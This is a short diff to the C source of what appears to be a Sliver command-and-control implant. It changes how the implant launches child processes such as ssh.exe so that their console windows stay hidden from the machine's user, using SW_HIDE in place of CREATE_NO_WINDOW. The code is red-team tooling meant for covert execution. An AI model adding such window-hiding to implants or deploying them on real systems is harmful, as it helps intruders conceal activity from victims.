@@ -283,7 +283,11 @@ int sliver_proc_exec(const char *path, const char *const *args, size_t argc, int
   si.StartupInfo.cb = sizeof(si);
   memset(&pi, 0, sizeof(pi));
 
-  si.StartupInfo.dwFlags = STARTF_USESTDHANDLES;
+  si.StartupInfo.dwFlags = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
+  /* Hide the console window a console child (ssh.exe, ...) would otherwise pop from a GUI-subsystem
+   * implant. CREATE_NO_WINDOW is not usable here: with no console, OpenSSH's console probe fails
+   * ('GetConsoleMode on STD_INPUT_HANDLE failed with 6'). */
+  si.StartupInfo.wShowWindow = SW_HIDE;
   /* After make-token the process runs as another user (possibly in another
    * session), where the inherited std handles can be NULL/invalid; handing those
    * to CreateProcess with STARTF_USESTDHANDLES crashes the caller. Fall back to
@@ -393,8 +397,6 @@ int sliver_proc_exec(const char *path, const char *const *args, size_t argc, int
     char resolved[MAX_PATH * 2];
     sliver_resolve_exe(path, resolved, sizeof(resolved));
     env_block = sliver_build_env_block(env, env_count, env_inherit);
-    /* Console children (ssh.exe, ...) must not pop a window when the implant is GUI-subsystem. */
-    create_flags |= CREATE_NO_WINDOW;
     BOOL created = CreateProcessA(resolved, cmdline, NULL, NULL, TRUE, create_flags, env_block,
                                   NULL, &si.StartupInfo, &pi);
     if (!created && (create_flags & EXTENDED_STARTUPINFO_PRESENT) != 0) {
